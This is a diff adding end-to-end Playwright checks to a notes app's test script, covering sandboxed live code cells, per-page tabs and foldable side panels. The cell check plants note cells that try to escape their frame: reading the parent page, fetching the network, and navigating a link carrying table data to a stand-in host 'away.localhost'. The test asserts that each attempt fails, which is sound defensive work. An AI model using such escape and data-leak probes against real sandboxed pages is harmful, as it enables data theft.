@@ -9,6 +9,7 @@
 //   `node scripts/run.ts screenshots`  its views on the browser host, at deviceScaleFactor 2, into
 //            tests/screenshots/ (statewalker-platform#338)
 
+import assert from "node:assert/strict";
 import { localHost } from "@statewalker/core.host.node";
 import {
   HOSTS,
@@ -73,10 +74,179 @@ async function attachChecks(
     const after = await outline();
     if (!after.includes("Written in tab one")) throw new Error(`tab two's outline: ${after}`);
     console.log(`   tab two heard the write of tab one; its outline: ${before} -> ${after}`);
+    await cellsCheck(one);
+    await tabsCheck(one, two);
+    await sidesCheck(one);
   } finally {
     await context.close();
     server.close();
   }
+}
+
+/** A note's live cells in their frames: a table edited in the note reaches a cell through another,
+ * and no cell reaches the page or the network. */
+async function cellsCheck(tab: Json) {
+  console.log("\n25. Live cells: a note's cells run in frames apart from the page");
+  const uri = "resource://notes/roof.md";
+  const cell = (code: string) => `\`\`\`js cell\n${code}\n\`\`\`\n\n`;
+  const text = [
+    "# Roof\n\n",
+    cell('display("to pay " + total)'),
+    cell("const total = d3.sum(tables.Costs, (d) => d.Cost)"),
+    cell('display(await fetch("/").then(() => "network", () => "no network"))'),
+    cell(
+      'const page = window.parent;\ntry { display(page.document.title) } catch { display("no page") }',
+    ),
+    // the ways out a frame's own policy doesn't close: where the frame itself goes
+    cell(
+      'const link = Object.assign(document.createElement("a"), { href: "http://away.localhost:9/?" + tables.Costs[0].Item, textContent: "away" });\ndisplay(link);\nsetTimeout(() => link.click(), 300);',
+    ),
+    cell(
+      'const own = Object.assign(document.createElement("a"), { href: "/auth/none" });\nconst shown = display(own);\nconst said = await new Promise((done) => setTimeout(() => {\n  const frame = own.ownerDocument.defaultView;\n  own.click();\n  setTimeout(() => { try { frame.fetch("/").then(() => done("fetched"), () => done("shut in")) } catch { done("shut in") } }, 700);\n}, 300));',
+    ),
+    cell("display(said)"),
+    "## Costs\n\n| Item | Cost |\n| --- | --- |\n| Slate | 400 |\n| Wood | 30 |\n",
+  ].join("");
+  await tab.evaluate(
+    ([uri, text]: string[]) =>
+      (window as Json).pm.call("runtime", "alice/notes", "run", "system.files/write", {
+        uri,
+        text,
+      }),
+    [uri, text],
+  );
+  const asked: string[] = [];
+  tab.on("request", (request: Json) => {
+    if (/away\.localhost|sbx-.*\/(auth|api)\//.test(request.url())) asked.push(request.url());
+  });
+  await tab.locator(`[data-uri="${uri}"]`).first().click();
+  const note = tab.getByTestId("pt-editable");
+  const result = (n: number, said: string) =>
+    note
+      .getByTestId("pt-cell")
+      .nth(n)
+      .contentFrame()
+      .locator("iframe")
+      .contentFrame()
+      .getByText(said)
+      .waitFor();
+  // nothing runs before the reader says so
+  await note.getByText("Run the cells of this note").first().click();
+  await result(0, "to pay 430");
+  await result(2, "no network");
+  await result(3, "no page");
+  await result(6, "shut in");
+  if (asked.length) throw new Error(`a cell's frame left its page: ${asked}`);
+  await note.getByText("30", { exact: true }).click();
+  await tab.waitForTimeout(300); // the editor hears of the click a little later
+  await tab.keyboard.press("End");
+  await tab.keyboard.type("0");
+  await result(0, "to pay 700");
+  console.log("   a cost edited in the table: to pay 430 -> 700; no network, no page, no way out");
+}
+
+/** Each page has its own tabs of files: a link opens in its note's tab, whose Back returns, or with
+ * Ctrl in a new one; what one page opens or closes, the other does not. */
+async function tabsCheck(one: Json, two: Json) {
+  console.log("\n26. Tabs: each page has its own, and each tab its history");
+  const at = (name: string) => `resource://notes/${name}.md`;
+  const write = (name: string, text: string) =>
+    one.evaluate(
+      ([uri, text]: string[]) =>
+        (window as Json).pm.call("runtime", "alice/notes", "run", "system.files/write", {
+          uri,
+          text,
+        }),
+      [at(name), text],
+    );
+  await write("shore", "# Shore\n\nSee [the pier](pier.md).\n");
+  await write("pier", "# Pier\n\nBeyond is [the sea](sea.md).\n");
+  await write("sea", "# Sea\n\nDeep water.\n");
+  /** The page's tabs of these notes, in order. */
+  const tabs = async (page: Json, expected: string[]) => {
+    const now = () =>
+      page
+        .locator('[data-tab^="editor:"]')
+        .evaluateAll((all: HTMLElement[]) => all.map((e) => e.dataset.tab)) as Promise<string[]>;
+    const wanted = expected.map((name) => `editor:${at(name)}`);
+    for (let i = 0; ; i++) {
+      const shown = (await now()).filter((id) => /\/(shore|pier|sea)\.md/.test(id));
+      if (shown.join() === wanted.join()) return;
+      assert.ok(i < 50, `tabs: ${shown.join()} instead of ${wanted.join()}`);
+      await page.waitForTimeout(100);
+    }
+  };
+  const link = (page: Json, text: string) => page.getByTestId("pt-editable").getByText(text);
+  await one
+    .locator(`[data-uri="${at("shore")}"]`)
+    .first()
+    .click();
+  await link(one, "the pier").click();
+  await link(one, "the sea").waitFor();
+  await tabs(one, ["pier"]);
+  await one.getByRole("button", { name: "Back" }).click();
+  await link(one, "the pier").waitFor();
+  await tabs(one, ["shore"]);
+  await one.keyboard.press("Control+Alt+ArrowRight");
+  await link(one, "the sea").click({ modifiers: ["Control"] });
+  await link(one, "Deep water.").waitFor();
+  await tabs(one, ["pier", "sea"]);
+  await tabs(two, []);
+  await two
+    .locator(`[data-uri="${at("sea")}"]`)
+    .first()
+    .click();
+  await tabs(two, ["sea"]);
+  await one.keyboard.press("Alt+w");
+  await tabs(one, ["pier"]);
+  await link(two, "Deep water.").waitFor();
+  await one.reload();
+  await one.evaluate(() => (window as Json).pm.booted);
+  await tabs(one, ["pier"]);
+  await one.getByRole("button", { name: "Back" }).click();
+  await link(one, "the pier").waitFor();
+  console.log(
+    "   a link followed, back, forward, a new tab; the other page's stay; kept on reload",
+  );
+}
+
+/** A side of the page folds and comes back as wide as it was, with two groups in it too; the menus
+ * open from one button; at phone width the explorer is in a drawer. */
+async function sidesCheck(page: Json) {
+  console.log("\n27. Sides: they fold away, and are drawers on a phone");
+  const explorer = page.locator('[data-panel="explorer"]');
+  const side = page.getByRole("button", { name: "Left Side" });
+  await explorer.waitFor();
+  const wide = (await explorer.boundingBox()).width;
+  await side.click();
+  await explorer.waitFor({ state: "hidden" });
+  await page.reload();
+  await page.evaluate(() => (window as Json).pm.booted);
+  await page.getByTestId("pt-editable").waitFor();
+  assert.equal(await explorer.isVisible(), false, "the side is open after a reload");
+  await side.click();
+  await explorer.waitFor();
+  const back = (await explorer.boundingBox()).width;
+  assert.ok(Math.abs(back - wide) < 2, `the explorer is ${back} px wide, not ${wide}`);
+  await side.click();
+  await explorer.waitFor({ state: "hidden" });
+  await page.getByRole("menuitem", { name: "Menu", exact: true }).click();
+  await page.getByRole("menuitem", { name: "View", exact: true }).click();
+  await page.getByRole("menuitem", { name: /^Explorer/ }).click();
+  await explorer.waitFor();
+
+  const size = page.viewportSize();
+  await page.setViewportSize({ width: 390, height: 800 });
+  const drawer = page.locator("[data-drawer]");
+  const foot = page.locator('nav[aria-label="Actions"]');
+  await foot.getByRole("button", { name: "Explorer" }).click();
+  await drawer.locator('[data-uri="resource://notes/sea.md"]').first().click();
+  await drawer.waitFor({ state: "detached" });
+  await page.getByTestId("pt-editable").getByText("Deep water.").waitFor();
+  const across = await page.evaluate(() => document.documentElement.scrollWidth);
+  assert.ok(across <= 390, `the phone's page is ${across} px wide`);
+  await page.setViewportSize(size);
+  console.log("   the explorer folded, kept so on reload, as wide as before; a drawer on a phone");
 }
 
 const [command = "serve", kind = "node", port = "8080"] = process.argv.slice(2);
